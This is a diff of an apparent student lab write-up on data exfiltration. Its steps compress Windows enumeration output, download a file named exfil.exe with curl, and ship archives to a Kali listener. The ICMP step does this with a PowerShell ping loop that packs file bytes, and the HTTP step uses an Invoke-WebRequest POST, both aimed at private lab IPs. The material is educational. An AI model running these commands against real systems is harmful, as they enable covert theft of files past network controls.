@@ -108,7 +108,7 @@ This is useful because it reveals the DNS server that is being used by the machi
 
 After completing all enumeration commands, compress all output files into one archive using each of these compression tools from the “Lab Environment Setup.”
 
-* Switch to WindowsISE, type in [the following script](https://github.com/aljimenez28/SEC-335/blob/main/enum.ddf) and make it into a .dds file. Then type in the ``Compress-Archive`` command to compress it into a zip file
+* Switch to WindowsISE, type in [the following script](https://github.com/aljimenez28/SEC-335/blob/main/enum.ddf) and make it into a .dds file. Then type in the ``Compress-Archive`` command below to compress it into a zip file
 
 ```
 Compress-Archive -Path C:\temp\*.txt -DestinationPath C:\temp\archives\enum_out_pscompress.zip
@@ -174,7 +174,11 @@ python3 -m http.server 8000
 <img width="640" height="314" alt="Screenshot 2026-10-02 200606" src="https://github.com/user-attachments/assets/4157a62d-1823-4c7a-8d97-a62831b573ba" />
 
 * Use the curl command
-> On Windows Machine
+> Windows Machine
+
+```
+curl.exe http://10.0.17.49:8000/exfil.exe -o exfil.exe
+```
 
 <img width="649" height="158" alt="Screenshot 2026-10-02 200805" src="https://github.com/user-attachments/assets/393343fd-35a4-4952-b49b-2f97bea228a9" />
 
@@ -251,7 +255,7 @@ Objective: Decompress each archive on Linux and verify data integrity.
 <img width="616" height="219" alt="Screenshot 2026-10-02 204753" src="https://github.com/user-attachments/assets/2a86e6a9-29e3-4859-8bdd-f421d42f2db1" />
 
 
-## Prerequisites 
+## 🌟 Prerequisites 
 
 * Install 7zip-full
 
@@ -329,3 +333,103 @@ Objective: Exfiltrate data using protocols not typically used for file transfer.
 
 <img width="639" height="488" alt="image" src="https://github.com/user-attachments/assets/51c02373-c2b0-458e-a83b-bbe1e70428f4" />
 
+## [Video](https://drive.google.com/file/d/1uQZku97aiqF6UzUnlADkazMXu2n0PXt6/view?usp=sharing) of each exfiltration method working
+
+## 🌟 Prerequisites
+
+### Make file for scripts for HTTP and ICMP listener
+
+<img width="603" height="70" alt="image" src="https://github.com/user-attachments/assets/933806c7-ba91-4cd3-b1f0-acdc34e73251" />
+
+> Don't forget to change the permissions and make them executable
+
+[ICMPListener.py](https://github.com/aljimenez28/SEC-335/blob/main/ICMPListener.py)
+
+[HTTPListener.py](https://github.com/aljimenez28/SEC-335/blob/main/HTTPListener.py)
+
+
+## ICMP
+
+### 1. Execute ICMP listener using ``sudo ./ICMPListener.py``
+
+<img width="583" height="73" alt="image" src="https://github.com/user-attachments/assets/8a08cb79-f1b7-4d2f-a68b-bef1cd8ace1f" />
+
+### 2. Go to Windows and execute the command to send the data
+
+```
+$ping = New-Object System.Net.Networkinformation.ping; foreach($Data in Get-Content -Path "C:/temp/output_7za.zip" -Encoding Byte -ReadCount 1024) { $ping.Send("10.0.17.36", 1500, $Data) }
+```
+
+<img width="842" height="596" alt="image" src="https://github.com/user-attachments/assets/92acf402-b53a-4f55-87a9-e64b9e373b5f" />
+
+
+> This command states that for each piece of data in the the path C:/temp/archives/enum_out_7z.zip, it will send it to the ip address 10.0.17.47
+
+* If you check kali, you should have output stating "Got chunk"
+
+<img width="604" height="297" alt="image" src="https://github.com/user-attachments/assets/3dabfe0c-7be9-4859-b7a7-874599c3a799" />
+
+### 3. Verify the contents of the files are readable
+
+* Unzip the reassembled_output file
+
+```
+unzip reassembled_output -d icmp_output
+```
+
+<img width="398" height="258" alt="image" src="https://github.com/user-attachments/assets/9d1ede1e-4c56-429a-b132-b6a1886a552e" />
+
+* Go into the icmp_output directory and check for the files
+
+<img width="944" height="124" alt="image" src="https://github.com/user-attachments/assets/dc321756-ea70-4797-9e8c-ce6759585846" />
+
+* Open file and check to see if contents are readable
+
+<img width="492" height="499" alt="image" src="https://github.com/user-attachments/assets/24045f42-b01a-4889-99b7-c6246c98fe87" />
+
+
+
+
+## HTTP
+
+### 1. Execute HTTP listener using ``sudo ./HTTPListener.py``
+
+<img width="956" height="167" alt="image" src="https://github.com/user-attachments/assets/69bc845a-1c9d-4a39-8577-b77e4d106938" />
+
+### 2. Make sure bytes are readable and invoke the web request
+
+* Bytes command
+
+```
+$bytes = [System.IO.File]::ReadAllBytes("C:\temp\archives\enum_out_7z.zip")
+```
+
+* Web Request command
+
+```
+Invoke-WebRequest -Uri "http://10.0.17.47:8080/upload" -Method POST -Body $bytes -ContentType "application/octet-stream"
+```
+
+<img width="842" height="346" alt="image" src="https://github.com/user-attachments/assets/7466d421-4239-4bfd-a42a-546d22d4d632" />
+
+
+
+### 3. Verify the files were sent and that the files are readable
+
+* It should say that there were bytes received in the HTTP listener
+
+<img width="969" height="228" alt="image" src="https://github.com/user-attachments/assets/d2b7508c-de74-4086-96c1-21e4d202e7c2" />
+
+
+* Unzip recieved_file
+
+```
+unzip receieved_file -d output_http
+```
+
+<img width="395" height="255" alt="image" src="https://github.com/user-attachments/assets/f821c09d-3168-4ed6-801c-7bd9a157739f" />
+
+
+* Go to output_http directory and look inside a file to see if it's readable
+
+<img width="919" height="562" alt="image" src="https://github.com/user-attachments/assets/f1b4d795-8f47-4922-906c-702b56b34f83" />
